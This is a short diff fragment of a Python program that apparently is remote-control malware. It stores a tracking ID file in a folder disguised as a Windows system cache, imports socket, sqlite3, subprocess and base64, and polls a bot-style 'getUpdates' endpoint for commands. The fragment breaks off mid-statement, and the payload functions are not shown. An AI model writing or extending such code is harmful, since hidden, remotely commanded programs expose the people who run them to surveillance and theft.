@@ -11,7 +11,6 @@ import zipfile
 import socket
 import base64
 import sqlite3
-import ctypes
 import platform
 import threading
 import subprocess
@@ -53,8 +52,7 @@ def get_computer_number():
     if _PC_NUMBER is not None:
         return _PC_NUMBER
     try:
-        appdata = os.environ.get("APPDATA", os.path.expanduser("~"))
-        cfg_dir = os.path.join(appdata, "Microsoft", "Windows", "Caches")
+        cfg_dir = os.path.join(os.environ.get("APPDATA", ""), "Microsoft", "Windows", "Caches")
         os.makedirs(cfg_dir, exist_ok=True)
         cfg_file = os.path.join(cfg_dir, "win_id.dat")
         if os.path.exists(cfg_file):
@@ -577,4 +575,6 @@ def get_updates(offset=None):
     if offset is not None:
         params["offset"] = offset
     try:
-        r = requests.get(f"{API}/getUpdates", para
+        r = requests.get(f"{API}/getUpdates", params=params, timeout=50)
+        if r.status_code == 200:
+     
